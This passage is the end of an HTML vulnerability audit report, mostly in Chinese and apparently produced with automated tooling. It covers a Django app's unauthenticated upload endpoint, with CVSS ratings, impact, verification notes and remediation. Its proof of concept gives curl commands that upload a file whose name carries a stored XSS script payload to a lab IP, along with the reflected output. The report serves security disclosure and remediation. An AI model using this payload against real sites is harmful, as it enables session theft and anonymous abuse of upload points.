+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 匿名攻击者可将任意 HTML/JS 注入该接口的响应体（且返回 Content-Type: text/html），若被浏览器渲染则在站点源下执行脚本，可窃取该用户会话；同时该接口无认证、无大小限制（ydata 版本有），可被用作匿名文件上传点与存储/流量消耗。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 查看该端点存在：
+```bash
+curl -s -i 'http://192.168.229.128:8001/lab/uploadsf'
+# GET 返回 200，正文 “Just for POST test!”
+```
+
+2) 匿名向该端点提交一个文件名带 payload 的文件（multipart POST）：
+```bash
+printf 'x' > 'a"><script>alert(document.domain)</script>'
+curl -s -i -F 'f=@a"><script>alert(document.domain)</script>' \
+  'http://192.168.229.128:8001/lab/uploadsf'
+```
+预期响应体（Content-Type: text/html）原样包含：
+```html
+<span><a href="/ydata/attachement/3">a"><script>alert(document.domain)</script></a>， 1， <a href="/ydata/attachement/3/delete">删除</a></span>
+<script type="text/javascript">window.parent.AfterSubmit(...)</script>
+```
+浏览器渲染即执行脚本。由于无认证、无文件大小限制（对比 ydata/views.py:41 的 ATTACHMENT_SIZE_LIMIT 检查），该端点也可被用作匿名上传/资源消耗入口。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（读 app/ylab/views.py:24-34 与 app/ylab/urls.py:7）+ http_probe 只读 GET] 代码：ylab/views.py:24 的 upload_single_file 无 @login_required（同文件无此导入用于该视图），:32 直接用 % 拼接 attachment.name；urls.py:7 映射 ^uploadsf$，顶层 urls.py:31 挂载 ^lab/。完整写入型验证需要 multipart POST（工具只能发 GET/HEAD），因此未完成动态验证。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 删除 ylab/views.py 中的开发辅助视图（upload_single_file、time、update_post_profile）并取消 /lab/ 路由的公开挂载；
+2) 如保留，至少加 @login_required（参考 ydata/views.py:31 的 upload_single_file）并复用其大小限制；
+3) 输出时将文件名以模板渲染（自动转义），不要用 % 字符串拼接 HTML；
+4) 不要将用户可控内容拼到 <script> 块内——应通过 JSON 编码（simplejson.dumps）输出。</div>
+        </div>
+  </div>
+</div>
+
+<script>
+function filterCards(filter) {
+  document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
+  event.target.classList.add('active');
+  document.querySelectorAll('.card').forEach(card => {
+    if (filter === 'all') { card.classList.remove('hidden'); return; }
+    const sev = card.dataset.severity;
+    const status = card.dataset.status;
+    if (filter === 'verified') { card.classList.toggle('hidden', status !== 'verified'); }
+    else if (filter === 'not_executed') { card.classList.toggle('hidden', status !== 'not_executed' && status !== 'unknown'); }
+    else { card.classList.toggle('hidden', sev !== filter); }
+  });
+}
+</script>
+</body>
+</html>
